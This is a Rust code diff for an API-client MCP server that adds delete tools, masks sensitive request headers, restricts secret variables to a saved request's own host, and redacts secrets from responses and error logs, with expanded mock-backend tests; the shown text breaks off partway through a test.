@@ -26,8 +26,20 @@ const MAX_CONCURRENT_CONNS: usize = 32;
 const ACCEPT_POLL_INTERVAL: Duration = Duration::from_millis(20);
 const IO_TIMEOUT: Duration = Duration::from_secs(5);
 const MASK: &str = "********";
+const REDACTED: &str = "[REDACTED]";
 const ALLOWED_METHODS: [&str; 7] = ["GET", "POST", "PUT", "PATCH", "DELETE", "HEAD", "OPTIONS"];
 const PUBLIC_AUTH_KEYS: [&str; 5] = ["username", "in", "add_to", "prefix", "type"];
+const SENSITIVE_HEADER_EXACT: [&str; 7] = [
+    "authorization",
+    "proxy-authorization",
+    "x-api-key",
+    "api-key",
+    "x-auth-token",
+    "cookie",
+    "set-cookie",
+];
+const SENSITIVE_HEADER_SUBSTRINGS: [&str; 6] =
+    ["token", "secret", "api-key", "apikey", "password", "auth"];
 
 // ---------- Public config & status types ----------
 
@@ -1022,7 +1034,7 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
         ),
         tool_def(
             "list_requests",
-            "List requests inside a collection (auth secrets are masked).",
+            "List requests inside a collection (auth and sensitive header secrets are masked).",
             json!({
                 "collection_id": { "type": "integer", "description": "Collection ID" }
             }),
@@ -1030,7 +1042,7 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
         ),
         tool_def(
             "get_request",
-            "Get a single request by ID (auth secrets are masked).",
+            "Get a single request by ID (auth and sensitive header secrets are masked).",
             json!({
                 "request_id": { "type": "integer", "description": "Request ID" }
             }),
@@ -1083,6 +1095,14 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
                 &["workspace_id", "name"],
             ),
             tool_def(
+                "delete_collection",
+                "Delete a collection by ID.",
+                json!({
+                    "collection_id": { "type": "integer" }
+                }),
+                &["collection_id"],
+            ),
+            tool_def(
                 "create_folder",
                 "Create a new folder in a collection.",
                 json!({
@@ -1092,6 +1112,14 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
                     "position": { "type": "integer" }
                 }),
                 &["collection_id", "name"],
+            ),
+            tool_def(
+                "delete_folder",
+                "Delete a folder by ID.",
+                json!({
+                    "folder_id": { "type": "integer" }
+                }),
+                &["folder_id"],
             ),
             tool_def(
                 "create_request",
@@ -1151,6 +1179,14 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
                 &["workspace_id", "name"],
             ),
             tool_def(
+                "delete_environment",
+                "Delete an environment by ID.",
+                json!({
+                    "environment_id": { "type": "integer" }
+                }),
+                &["environment_id"],
+            ),
+            tool_def(
                 "upsert_variable",
                 "Create or update a variable in an environment or collection.",
                 json!({
@@ -1161,6 +1197,14 @@ fn list_tools(cfg: &McpConfig) -> Vec<Value> {
                     "is_secret": { "type": "boolean" }
                 }),
                 &["key", "value"],
+            ),
+            tool_def(
+                "delete_variable",
+                "Delete a variable by ID.",
+                json!({
+                    "variable_id": { "type": "integer" }
+                }),
+                &["variable_id"],
             ),
         ]);
     }
@@ -1197,6 +1241,47 @@ fn mask_variable(val: &mut Value) {
     }
 }
 
+fn is_sensitive_header(name: &str) -> bool {
+    let lower = name.trim().to_ascii_lowercase();
+    SENSITIVE_HEADER_EXACT.contains(&lower.as_str())
+        || SENSITIVE_HEADER_SUBSTRINGS
+            .iter()
+            .any(|sub| lower.contains(sub))
+}
+
+fn mask_header_value(v: &mut Value) {
+    let is_empty_str = v.as_str().is_some_and(str::is_empty);
+    if !v.is_null() && !is_empty_str {
+        *v = Value::String(MASK.to_string());
+    }
+}
+
+fn mask_headers(headers: &mut Value) {
+    match headers {
+        Value::Array(items) => {
+            for item in items {
+                let is_sensitive = item
+                    .get("key")
+                    .and_then(Value::as_str)
+                    .is_some_and(is_sensitive_header);
+                if is_sensitive {
+                    if let Some(v) = item.get_mut("value") {
+                        mask_header_value(v);
+                    }
+                }
+            }
+        }
+        Value::Object(map) => {
+            for (k, v) in map.iter_mut() {
+                if is_sensitive_header(k) {
+                    mask_header_value(v);
+                }
+            }
+        }
+        _ => {}
+    }
+}
+
 fn mask_auth_config(auth_config: &mut Value) {
     if let Some(map) = auth_config.as_object_mut() {
         for (k, v) in map.iter_mut() {
@@ -1213,6 +1298,94 @@ fn mask_auth_config(auth_config: &mut Value) {
 fn mask_request(val: &mut Value) {
     if let Some(cfg) = val.get_mut("auth_config") {
         mask_auth_config(cfg);
+    }
+    if let Some(headers) = val.get_mut("headers") {
+        mask_headers(headers);
+    }
+}
+
+fn merge_masked_auth_config(incoming: &mut Value, existing: &Value) {
+    let (Some(in_map), Some(ex_map)) = (incoming.as_object_mut(), existing.as_object()) else {
+        return;
+    };
+    for (k, v) in in_map.iter_mut() {
+        if v.as_str() == Some(MASK) {
+            if let Some(orig) = ex_map.get(k) {
+                *v = orig.clone();
+            }
+        }
+    }
+}
+
+fn collect_existing_headers_by_key(existing: &Value) -> HashMap<String, Vec<Value>> {
+    let mut by_key: HashMap<String, Vec<Value>> = HashMap::new();
+    match existing {
+        Value::Array(items) => {
+            for item in items {
+                let Some(k) = item.get("key").and_then(Value::as_str) else {
+                    continue;
+                };
+                let lk = k.trim().to_ascii_lowercase();
+                if lk.is_empty() {
+                    continue;
+                }
+                let val = item.get("value").cloned().unwrap_or(Value::Null);
+                by_key.entry(lk).or_default().push(val);
+            }
+        }
+        Value::Object(map) => {
+            for (k, v) in map {
+                let lk = k.trim().to_ascii_lowercase();
+                if lk.is_empty() {
+                    continue;
+                }
+                by_key.entry(lk).or_default().push(v.clone());
+            }
+        }
+        _ => {}
+    }
+    by_key
+}
+
+fn merge_masked_headers(incoming: &mut Value, existing: &Value) {
+    let existing_by_key = collect_existing_headers_by_key(existing);
+    if existing_by_key.is_empty() {
+        return;
+    }
+    match incoming {
+        Value::Array(items) => {
+            let mut seen: HashMap<String, usize> = HashMap::new();
+            for item in items {
+                let Some(k) = item.get("key").and_then(Value::as_str) else {
+                    continue;
+                };
+                let lk = k.trim().to_ascii_lowercase();
+                if lk.is_empty() {
+                    continue;
+                }
+                let idx = *seen.entry(lk.clone()).or_insert(0);
+                *seen.get_mut(&lk).unwrap() += 1;
+                if let Some(v) = item.get_mut("value") {
+                    if v.as_str() == Some(MASK) {
+                        if let Some(orig) = existing_by_key.get(&lk).and_then(|vals| vals.get(idx))
+                        {
+                            *v = orig.clone();
+                        }
+                    }
+                }
+            }
+        }
+        Value::Object(map) => {
+            for (k, v) in map.iter_mut() {
+                if v.as_str() == Some(MASK) {
+                    let lk = k.trim().to_ascii_lowercase();
+                    if let Some(orig) = existing_by_key.get(&lk).and_then(|vals| vals.first()) {
+                        *v = orig.clone();
+                    }
+                }
+            }
+        }
+        _ => {}
     }
 }
 
@@ -1281,12 +1454,16 @@ fn dispatch_tool(
     let is_write = matches!(
         name,
         "create_collection"
+            | "delete_collection"
             | "create_folder"
+            | "delete_folder"
             | "create_request"
             | "update_request"
             | "delete_request"
             | "create_environment"
+            | "delete_environment"
             | "upsert_variable"
+            | "delete_variable"
     );
     if is_write && !cfg.allow_write {
         return Ok(tool_err(
@@ -1359,6 +1536,8 @@ fn dispatch_tool(
                 Some(json!({ "workspace": wid, "name": name })),
             )
         })(),
+        "delete_collection" => req_u64(args, "collection_id")
+            .and_then(|cid| backend.api("DELETE", &format!("/api/collections/{cid}/"), None)),
         "create_folder" => (|| {
             let cid = req_u64(args, "collection_id")?;
             let name = req_str(args, "name")?;
@@ -1373,6 +1552,8 @@ fn dispatch_tool(
             }
             backend.api("POST", "/api/folders/", Some(body))
         })(),
+        "delete_folder" => req_u64(args, "folder_id")
+            .and_then(|fid| backend.api("DELETE", &format!("/api/folders/{fid}/"), None)),
         "create_request" => (|| {
             let cid = req_u64(args, "collection_id")?;
             let name = req_str(args, "name")?;
@@ -1432,6 +1613,19 @@ fn dispatch_tool(
                     body.insert(field.to_string(), v.clone());
                 }
             }
+            if body.contains_key("auth_config") || body.contains_key("headers") {
+                let existing = backend.api("GET", &format!("/api/requests/{rid}/"), None)?;
+                if let Some(in_auth) = body.get_mut("auth_config") {
+                    if let Some(ex_auth) = existing.get("auth_config") {
+                        merge_masked_auth_config(in_auth, ex_auth);
+                    }
+                }
+                if let Some(in_headers) = body.get_mut("headers") {
+                    if let Some(ex_headers) = existing.get("headers") {
+                        merge_masked_headers(in_headers, ex_headers);
+                    }
+                }
+            }
             let mut val = backend.api(
                 "PATCH",
                 &format!("/api/requests/{rid}/"),
@@ -1451,7 +1645,11 @@ fn dispatch_tool(
                 Some(json!({ "workspace": wid, "name": name })),
             )
         })(),
+        "delete_environment" => req_u64(args, "environment_id")
+            .and_then(|eid| backend.api("DELETE", &format!("/api/environments/{eid}/"), None)),
         "upsert_variable" => tool_upsert_variable(backend, args),
+        "delete_variable" => req_u64(args, "variable_id")
+            .and_then(|vid| backend.api("DELETE", &format!("/api/variables/{vid}/"), None)),
 
         // --- Send tool ---
         "send_request" => tool_send_request(backend, args),
@@ -1525,13 +1723,24 @@ fn tool_upsert_variable(backend: &dyn McpBackend, args: &Value) -> Result<Value,
 
 // ---------- Variable substitution & live send ----------
 
+struct LoadedVar {
+    value: String,
+    is_secret: bool,
+}
+
 fn is_var_key_char(b: u8) -> bool {
     b.is_ascii_alphanumeric() || matches!(b, b'_' | b'.' | b'-')
 }
 
 /// Replaces `{{key}}` (allowing optional inner whitespace) using `vars`.
-/// Leaves unknown placeholders unchanged; refuses to substitute masked `"********"` values.
-fn substitute_vars(text: &str, vars: &HashMap<String, String>) -> Result<String, String> {
+/// Leaves unknown placeholders unchanged; refuses to substitute masked `"********"` values
+/// or secret variables when `allow_secrets` is false.
+fn substitute_vars(
+    text: &str,
+    vars: &HashMap<String, LoadedVar>,
+    allow_secrets: bool,
+    secret_values: &mut Vec<String>,
+) -> Result<String, String> {
     let bytes = text.as_bytes();
     let mut out = String::with_capacity(text.len());
     let mut i = 0;
@@ -1541,13 +1750,21 @@ fn substitute_vars(text: &str, vars: &HashMap<String, String>) -> Result<String,
                 let raw_inner = &text[i + 2..i + 2 + close_rel];
                 let key = raw_inner.trim();
                 if !key.is_empty() && key.bytes().all(is_var_key_char) {
-                    if let Some(val) = vars.get(key) {
-                        if val == MASK {
+                    if let Some(var) = vars.get(key) {
+                        if var.is_secret && !allow_secrets {
+                            return Err(format!(
+                                "Secret variable \"{key}\" can only be sent to the saved request's configured host and cannot be used in ad-hoc requests or cross-host URL overrides."
+                            ));
+                        }
+                        if var.value == MASK {
                             return Err(format!(
                                 "Secret variable \"{key}\" is masked and cannot be sent."
                             ));
                         }
-                        out.push_str(val);
+                        if var.is_secret && !var.value.is_empty() {
+                            secret_values.push(var.value.clone());
+                        }
+                        out.push_str(&var.value);
                     } else {
                         out.push_str(&text[i..i + 2 + close_rel + 2]);
                     }
@@ -1566,7 +1783,7 @@ fn substitute_vars(text: &str, vars: &HashMap<String, String>) -> Result<String,
 fn load_vars_into(
     backend: &dyn McpBackend,
     query: &str,
-    map: &mut HashMap<String, String>,
+    map: &mut HashMap<String, LoadedVar>,
 ) -> Result<(), String> {
     let res = backend.api("GET", &format!("/api/variables/?{query}"), None)?;
     for item in extract_items(&res) {
@@ -1578,9 +1795,152 @@ fn load_vars_into(
             continue;
         }
         let val = item.get("value").and_then(Value::as_str).unwrap_or("");
-        map.insert(key.to_string(), val.to_string());
+        let is_secret = item
+            .get("is_secret")
+            .and_then(Value::as_bool)
+            .unwrap_or(false);
+        map.insert(
+            key.to_string(),
+            LoadedVar {
+                value: val.to_string(),
+                is_secret,
+            },
+        );
     }
     Ok(())
+}
+
+fn url_origin_key(
+    raw: &str,
+    vars: &HashMap<String, LoadedVar>,
+) -> Option<(String, String, Option<u16>)> {
+    let mut ignored = Vec::new();
+    let resolved = substitute_vars(raw, vars, false, &mut ignored).ok()?;
+    let parsed = reqwest::Url::parse(resolved.trim()).ok()?;
+    if !matches!(parsed.scheme(), "http" | "https") {
+        return None;
+    }
+    let host = parsed.host_str()?.to_ascii_lowercase();
+    Some((
+        parsed.scheme().to_string(),
+        host,
+        parsed.port_or_known_default(),
+    ))
+}
+
+fn percent_encode(s: &str, space_as_plus: bool, lowercase: bool) -> String {
+    const UPPER: &[u8; 16] = b"0123456789ABCDEF";
+    const LOWER: &[u8; 16] = b"0123456789abcdef";
+    let hex = if lowercase { LOWER } else { UPPER };
+    let mut out = String::with_capacity(s.len());
+    for &b in s.as_bytes() {
+        if b.is_ascii_alphanumeric() || matches!(b, b'-' | b'_' | b'.' | b'~') {
+            out.push(b as char);
+        } else if space_as_plus && b == b' ' {
+            out.push('+');
+        } else {
+            out.push('%');
+            out.push(hex[(b >> 4) as usize] as char);
+            out.push(hex[(b & 0x0f) as usize] as char);
+        }
+    }
+    out
+}
+
+fn build_redaction_targets(raw_secrets: &[String]) -> Vec<String> {
+    let mut targets = Vec::new();
+    for secret in raw_secrets {
+        if secret.len() < 4 || secret == MASK {
+            continue;
+        }
+        if !targets.contains(secret) {
+            targets.push(secret.clone());
+        }
+        for variant in [
+            percent_encode(secret, false, false),
+            percent_encode(secret, false, true),
+            percent_encode(secret, true, false),
+            percent_encode(secret, true, true),
+        ] {
+            if variant != *secret && variant.len() >= 4 && !targets.contains(&variant) {
+                targets.push(variant);
+            }
+        }
+    }
+    targets.sort_by_key(|s| std::cmp::Reverse(s.len()));
+    targets
+}
+
+fn redact_str(text: &str, targets: &[String]) -> String {
+    if targets.is_empty() {
+        return text.to_string();
+    }
+    let mut out = text.to_string();
+    for secret in targets {
+        if out.contains(secret.as_str()) {
+            out = out.replace(secret.as_str(), REDACTED);
+        }
+    }
+    out
+}
+
+fn redact_response(resp: &mut Value, targets: &[String]) {
+    if targets.is_empty() {
+        return;
+    }
+    if let Some(body) = resp.get("body").and_then(Value::as_str) {
+        let redacted = redact_str(body, targets);
+        if redacted != body {
+            resp["body"] = Value::String(redacted);
+        }
+    }
+    if let Some(headers) = resp.get_mut("headers") {
+        match headers {
+            Value::Array(items) => {
+                for item in items {
+                    if let Some(val) = item.get("value").and_then(Value::as_str) {
+                        let redacted = redact_str(val, targets);
+                        if redacted != val {
+                            item["value"] = Value::String(redacted);
+                        }
+                    }
+                }
+            }
+            Value::Object(map) => {
+                for v in map.values_mut() {
+                    if let Some(val) = v.as_str() {
+                        let redacted = redact_str(val, targets);
+                        if redacted != val {
+                            *v = Value::String(redacted);
+                        }
+                    }
+                }
+            }
+            _ => {}
+        }
+    }
+}
+
+fn record_sensitive_header_secret(name: &str, value: &str, secret_values: &mut Vec<String>) {
+    if !is_sensitive_header(name) || value.is_empty() {
+        return;
+    }
+    let lower = name.trim().to_ascii_lowercase();
+    if matches!(lower.as_str(), "authorization" | "proxy-authorization") {
+        if let Some((scheme, rest)) = value.split_once(' ') {
+            let trimmed = rest.trim();
+            if !trimmed.is_empty()
+                && matches!(
+                    scheme.to_ascii_lowercase().as_str(),
+                    "bearer" | "basic" | "token" | "apikey" | "digest"
+                )
+            {
+                secret_values.push(trimmed.to_string());
+                return;
+            }
+        }
+    }
+    secret_values.push(value.to_string());
 }
 
 fn parse_headers_arg(val: &Value) -> Result<Vec<(String, String)>, String> {
@@ -1644,6 +2004,24 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
     if let Some(eid) = env_id {
         load_vars_into(backend, &format!("environment={eid}"), &mut vars)?;
     }
+    let mut secret_values: Vec<String> = Vec::new();
+
+    // Collect non-public secret strings from saved auth_config for response redaction.
+    if let Some(auth_map) = saved_req
+        .as_ref()
+        .and_then(|r| r.get("auth_config"))
+        .and_then(Value::as_object)
+    {
+        for (k, v) in auth_map {
+            if !PUBLIC_AUTH_KEYS.contains(&k.as_str()) {
+                if let Some(s) = v.as_str() {
+                    if !s.is_empty() && s != MASK {
+                        secret_values.push(s.to_string());
+                    }
+                }
+            }
+        }
+    }
 
     let raw_method = match args.get("method").and_then(Value::as_str) {
         Some(m) => m,
@@ -1655,15 +2033,30 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
     };
     let method = validate_method(raw_method)?;
 
-    let raw_url = match args.get("url").and_then(Value::as_str) {
+    let override_url = args.get("url").and_then(Value::as_str);
+    let saved_url = saved_req
+        .as_ref()
+        .and_then(|r| r.get("url"))
+        .and_then(Value::as_str);
+
+    // Only resolve secret variables for saved requests sent to their configured host/origin.
+    let allow_secrets = match (saved_url, override_url) {
+        (None, _) => false,
+        (Some(_), None) => true,
+        (Some(s_url), Some(o_url)) => {
+            match (url_origin_key(s_url, &vars), url_origin_key(o_url, &vars)) {
+                (Some(a), Some(b)) => a == b,
+                _ => false,
+            }
+        }
+    };
+
+    let raw_url = match override_url {
         Some(u) => u,
-        None => saved_req
-            .as_ref()
-            .and_then(|r| r.get("url"))
-            .and_then(Value::as_str)
+        None => saved_url
             .ok_or_else(|| "Missing url (provide request_id or explicit url).".to_string())?,
     };
-    let resolved_url = substitute_vars(raw_url, &vars)?;
+    let resolved_url = substitute_vars(raw_url, &vars, allow_secrets, &mut secret_values)?;
     let mut parsed_url = reqwest::Url::parse(resolved_url.trim())
         .map_err(|e| format!("Invalid URL \"{resolved_url}\": {e}"))?;
     if !matches!(parsed_url.scheme(), "http" | "https") {
@@ -1683,12 +2076,12 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                     continue;
                 }
                 let k = p.get("key").and_then(Value::as_str).unwrap_or("");
-                let rk = substitute_vars(k, &vars)?;
+                let rk = substitute_vars(k, &vars, allow_secrets, &mut secret_values)?;
                 if rk.trim().is_empty() {
                     continue;
                 }
                 let v = p.get("value").and_then(Value::as_str).unwrap_or("");
-                let rv = substitute_vars(v, &vars)?;
+                let rv = substitute_vars(v, &vars, allow_secrets, &mut secret_values)?;
                 pairs.push((rk.trim().to_string(), rv));
             }
             if !pairs.is_empty() {
@@ -1711,10 +2104,12 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
     };
     let mut headers = Vec::with_capacity(raw_headers.len());
     for (k, v) in raw_headers {
-        let rk = substitute_vars(&k, &vars)?;
-        let rv = substitute_vars(&v, &vars)?;
-        if !rk.trim().is_empty() {
-            headers.push((rk.trim().to_string(), rv));
+        let rk = substitute_vars(&k, &vars, allow_secrets, &mut secret_values)?;
+        let rv = substitute_vars(&v, &vars, allow_secrets, &mut secret_values)?;
+        let trimmed_k = rk.trim();
+        if !trimmed_k.is_empty() {
+            record_sensitive_header_secret(trimmed_k, &rv, &mut secret_values);
+            headers.push((trimmed_k.to_string(), rv));
         }
     }
 
@@ -1732,8 +2127,9 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                     if raw_tok == MASK {
                         return Err("Auth token is masked and cannot be sent.".to_string());
                     }
-                    let tok = substitute_vars(raw_tok, &vars)?;
+                    let tok = substitute_vars(raw_tok, &vars, allow_secrets, &mut secret_values)?;
                     if !tok.is_empty() {
+                        secret_values.push(tok.clone());
                         headers.push(("Authorization".to_string(), format!("Bearer {tok}")));
                     }
                 }
@@ -1749,9 +2145,13 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                     if raw_pass == MASK {
                         return Err("Auth password is masked and cannot be sent.".to_string());
                     }
-                    let user = substitute_vars(raw_user, &vars)?;
-                    let pass = substitute_vars(raw_pass, &vars)?;
+                    let user = substitute_vars(raw_user, &vars, allow_secrets, &mut secret_values)?;
+                    let pass = substitute_vars(raw_pass, &vars, allow_secrets, &mut secret_values)?;
+                    if !pass.is_empty() {
+                        secret_values.push(pass.clone());
+                    }
                     let encoded = BASE64.encode(format!("{user}:{pass}").as_bytes());
+                    secret_values.push(encoded.clone());
                     headers.push(("Authorization".to_string(), format!("Basic {encoded}")));
                 }
                 _ => {}
@@ -1762,7 +2162,12 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
     // Body: explicit override or derived from saved request.
     let body = match args.get("body") {
         Some(Value::Null) => None,
-        Some(Value::String(s)) => Some(substitute_vars(s, &vars)?),
+        Some(Value::String(s)) => Some(substitute_vars(
+            s,
+            &vars,
+            allow_secrets,
+            &mut secret_values,
+        )?),
         Some(_) => return Err("Invalid body argument: expected string.".to_string()),
         None => match saved_req.as_ref() {
             Some(r) => {
@@ -1773,7 +2178,12 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                         if raw.is_empty() {
                             None
                         } else {
-                            Some(substitute_vars(raw, &vars)?)
+                            Some(substitute_vars(
+                                raw,
+                                &vars,
+                                allow_secrets,
+                                &mut secret_values,
+                            )?)
                         }
                     }
                     "urlencoded" => {
@@ -1790,6 +2200,8 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                             let k = substitute_vars(
                                 f.get("key").and_then(Value::as_str).unwrap_or(""),
                                 &vars,
+                                allow_secrets,
+                                &mut secret_values,
                             )?;
                             if k.trim().is_empty() {
                                 continue;
@@ -1797,6 +2209,8 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
                             let v = substitute_vars(
                                 f.get("value").and_then(Value::as_str).unwrap_or(""),
                                 &vars,
+                                allow_secrets,
+                                &mut secret_values,
                             )?;
                             encoded_pairs.push((k.trim().to_string(), v));
                         }
@@ -1820,15 +2234,18 @@ fn tool_send_request(backend: &dyn McpBackend, args: &Value) -> Result<Value, St
         },
     };
 
+    let redaction_targets = build_redaction_targets(&secret_values);
     match backend.send_http(&method, &final_url, headers, body) {
-        Ok(resp) => {
+        Ok(mut resp) => {
+            redact_response(&mut resp, &redaction_targets);
             let status = resp.get("status").and_then(Value::as_u64).map(|s| s as u16);
             backend.log_console(&method, &final_url, status, "MCP send_request");
             Ok(resp)
         }
         Err(err) => {
-            backend.log_console(&method, &final_url, None, &format!("MCP error: {err}"));
-            Err(err)
+            let safe_err = redact_str(&err, &redaction_targets);
+            backend.log_console(&method, &final_url, None, &format!("MCP error: {safe_err}"));
+            Err(safe_err)
         }
     }
 }
@@ -1842,7 +2259,11 @@ mod tests {
     struct MockBackend {
         variables: Mutex<Vec<Value>>,
         requests: Mutex<Vec<Value>>,
+        saved_responses: Mutex<Vec<Value>>,
+        next_var_id: Mutex<u64>,
+        api_calls: Mutex<Vec<(String, String, Option<Value>)>>,
         sent_calls: Mutex<Vec<(String, String, Vec<(String, String)>, Option<String>)>>,
+        mock_http_response: Mutex<Value>,
         logs: Mutex<Vec<(String, String, Option<u16>, String)>>,
     }
 
@@ -1907,7 +2328,32 @@ mod tests {
                         "custom_secret": "xyz"
                     },
                 })]),
+                saved_responses: Mutex::new(vec![
+                    json!({
+                        "id": 200,
+                        "request": 100,
+                        "collection": 10,
+                        "name": "OK Response",
+                        "status": 200,
+                        "body": "{\"ok\":true}",
+                    }),
+                    json!({
+                        "id": 201,
+                        "request": 100,
+                        "collection": 11,
+                        "name": "Other Collection",
+                        "status": 404,
+                        "body": "{\"error\":\"not found\"}",
+                    }),
+                ]),
+                next_var_id: Mutex::new(50),
+                api_calls: Mutex::new(Vec::new()),
                 sent_calls: Mutex::new(Vec::new()),
+                mock_http_response: Mutex::new(json!({
+                    "status": 200,
+                    "statusText": "OK",
+                    "body": "{\"ok\":true}",
+                })),
                 logs: Mutex::new(Vec::new()),
             }
         }
@@ -1915,12 +2361,63 @@ mod tests {
 
     impl McpBackend for MockBackend {
         fn api(&self, method: &str, path: &str, body: Option<Value>) -> Result<Value, String> {
+            self.api_calls.lock().unwrap().push((
+                method.to_string(),
+                path.to_string(),
+                body.clone(),
+            ));
             let (p, q) = path.split_once('?').unwrap_or((path, ""));
             match (method, p) {
                 ("GET", "/api/workspaces/") => Ok(json!([{ "id": 1, "name": "Main" }])),
-                ("GET", "/api/requests/100/") => Ok(self.requests.lock().unwrap()[0].clone()),
                 ("GET", "/api/requests/") => {
                     Ok(Value::Array(self.requests.lock().unwrap().clone()))
+                }
+                ("GET", path_p) if path_p.starts_with("/api/requests/") => {
+                    let rid: u64 = path_p
+                        .trim_start_matches("/api/requests/")
+                        .trim_end_matches('/')
+                        .parse()
+                        .map_err(|_| format!("Bad request id: {path_p}"))?;
+                    self.requests
+                        .lock()
+                        .unwrap()
+                        .iter()
+                        .find(|r| r["id"].as_u64() == Some(rid))
+                        .cloned()
+                        .ok_or_else(|| "Request not found.".to_string())
+                }
+                ("POST", "/api/requests/") => {
+                    let mut obj = body.unwrap_or(json!({}));
+                    let mut reqs = self.requests.lock().unwrap();
+                    let next_id = reqs
+                        .iter()
+                        .filter_map(|r| r["id"].as_u64())
+                        .max()
+                        .unwrap_or(100)
+                        + 1;
+                    obj["id"] = json!(next_id);
+                    reqs.push(obj.clone());
+                    Ok(obj)
+                }
+                ("PATCH", path_p) if path_p.starts_with("/api/requests/") => {
+                    let rid: u64 = path_p
+                        .trim_start_matches("/api/requests/")
+                        .trim_end_matches('/')
+                        .parse()
+                        .map_err(|_| format!("Bad request id: {path_p}"))?;
+                    let mut reqs = self.requests.lock().unwrap();
+                    let r = reqs
+                        .iter_mut()
+                        .find(|r| r["id"].as_u64() == Some(rid))
+                        .ok_or_else(|| "Request not found.".to_string())?;
+                    if let (Some(target), Some(patch)) =
+                        (r.as_object_mut(), body.as_ref().and_then(Value::as_object))
+                    {
+                        for (k, v) in patch {
+                            target.insert(k.clone(), v.clone());
+                        }
+                    }
+                    Ok(r.clone())
                 }
                 ("GET", "/api/variables/") => {
                     let env_filter = q
@@ -1944,10 +2441,78 @@ mod tests {
                         .collect();
                     Ok(Value::Array(vars))
                 }
+                ("POST", "/api/variables/") => {
+                    let mut obj = body.unwrap_or(json!({}));
+                    let mut id_guard = self.next_var_id.lock().unwrap();
+                    let id = *id_guard;
+                    *id_guard += 1;
+                    obj["id"] = json!(id);
+                    self.variables.lock().unwrap().push(obj.clone());
+                    Ok(obj)
+                }
+                ("PATCH", path_p) if path_p.starts_with("/api/variables/") => {
+                    let vid: u64 = path_p
+                        .trim_start_matches("/api/variables/")
+                        .trim_end_matches('/')
+                        .parse()
+                        .map_err(|_| format!("Bad variable id: {path_p}"))?;
+                    let mut vars = self.variables.lock().unwrap();
+                    let v = vars
+                        .iter_mut()
+                        .find(|v| v["id"].as_u64() == Some(vid))
+                        .ok_or_else(|| "Variable not found.".to_string())?;
+                    if let (Some(target), Some(patch)) =
+                        (v.as_object_mut(), body.as_ref().and_then(Value::as_object))
+                    {
+                        for (k, val) in patch {
+                            target.insert(k.clone(), val.clone());
+                        }
+                    }
+                    Ok(v.clone())
+                }
+                ("GET", "/api/saved-responses/") => {
+                    let col_filter = q
+                        .split('&')
+                        .find_map(|kv| kv.strip_prefix("collection="))
+                        .and_then(|v| v.parse::<u64>().ok());
+                    let items = self
+                        .saved_responses
+                        .lock()
+                        .unwrap()
+                        .iter()
+                        .filter(|sr| {
+                            col_filter.is_none_or(|c| sr["collection"].as_u64() == Some(c))
+                        })
+                        .cloned()
+                        .collect();
+                    Ok(Value::Array(items))
+                }
+                ("GET", path_p) if path_p.starts_with("/api/saved-responses/") => {
+                    let srid: u64 = path_p
+                        .trim_start_matches("/api/saved-responses/")
+                        .trim_end_matches('/')
+                        .parse()
+                        .map_err(|_| format!("Bad saved response id: {path_p}"))?;
+                    self.saved_responses
+                        .lock()
+                        .unwrap()
+                        .iter()
+                        .find(|sr| sr["id"].as_u64() == Some(srid))
+                        .cloned()
+                        .ok_or_else(|| "Saved response not found.".to_string())
+                }
                 ("POST", "/api/collections/") => {
                     let mut obj = body.unwrap_or(json!({}));
                     obj["id"] = json!(55);
                     Ok(obj)
+                }
+                ("DELETE", path_p)
+                    if path_p.starts_with("/api/collections/")
+                        || path_p.starts_with("/api/folders/")
+                        || path_p.starts_with("/api/environments/")
+                        || path_p.starts_with("/api/variables/") =>
+                {
+                    Ok(Value::Null)
                 }
                 _ => Err(format!("Unhandled mock API call: {method} {path}")),
             }
@@ -1966,11 +2531,7 @@ mod tests {
                 headers,
                 body,
             ));
-            Ok(json!({
-                "status": 200,
-                "statusText": "OK",
-                "body": "{\"ok\":true}",
-            }))
+            Ok(self.mock_http_response.lock().unwrap().clone())
         }
 
         fn log_console(&self, method: &str, url: &str, status: Option<u16>, note: &str) {
@@ -2295,5 +2856,577 @@ mod tests {
         assert_eq!(t1.len(), 64);
         assert!(t1.bytes().all(|b| b.is_ascii_hexdigit()));
         assert_ne!(t1, t2);
+    }
+
+    #[test]
+    fn sensitive_header_detection_and_masking() {
+        for name in [
+            "Authorization",
+            "authorization",
+            "Proxy-Authorization",
+            "X-Api-Key",
+            "api-key",
+            "X-Auth-Token",
+            "Cookie",
+            "Set-Cookie",
+            "X-Custom-Token",
+            "X-Client-Secret",
+            "X-My-ApiKey",
+            "X-User-Password",
+            "X-Service-Auth",
+        ] {
+            assert!(is_sensitive_header(name), "expected sensitive: {name}");
+        }
+        for name in ["Accept", "Content-Type", "User-Agent", "X-Request-Id"] {
+            assert!(!is_sensitive_header(name), "expected non-sensitive: {name}");
+        }
+
+        let cfg = base_cfg(true, false);
+        let backend = MockBackend::new();
+        let headers = json!([
+            { "key": "X-Api-Key", "value": "secret-api-key", "enabled": true },
+            { "key": "Authorization", "value": "Bearer jwt-1234", "enabled": true },
+            { "key": "Cookie", "value": "sid=topsecret", "enabled": true },
+            { "key": "Accept", "value": "application/json", "enabled": true },
+            { "key": "Content-Type", "value": "application/json", "enabled": true },
+        ]);
+
+        // create_request masks sensitive headers in response
+        let create_resp = call(
+            &cfg,
+            &backend,
+            json!({
+                "jsonrpc": "2.0",
+                "id": 1,
+                "method": "tools/call",
+                "params": {
+                    "name": "create_request",
+                    "arguments": {
+                        "collection_id": 10,
+                        "name": "Headers Test",
+                        "method": "GET",
+                        "url": "https://api.example.test/items",
+                        "headers": headers,
+                    }
+                }
+            }),
+        )
+        .unwrap();
+        let created: Value = serde_json::from_str(
+            create_resp["result"]["content"][0]["text"]
+                .as_str()
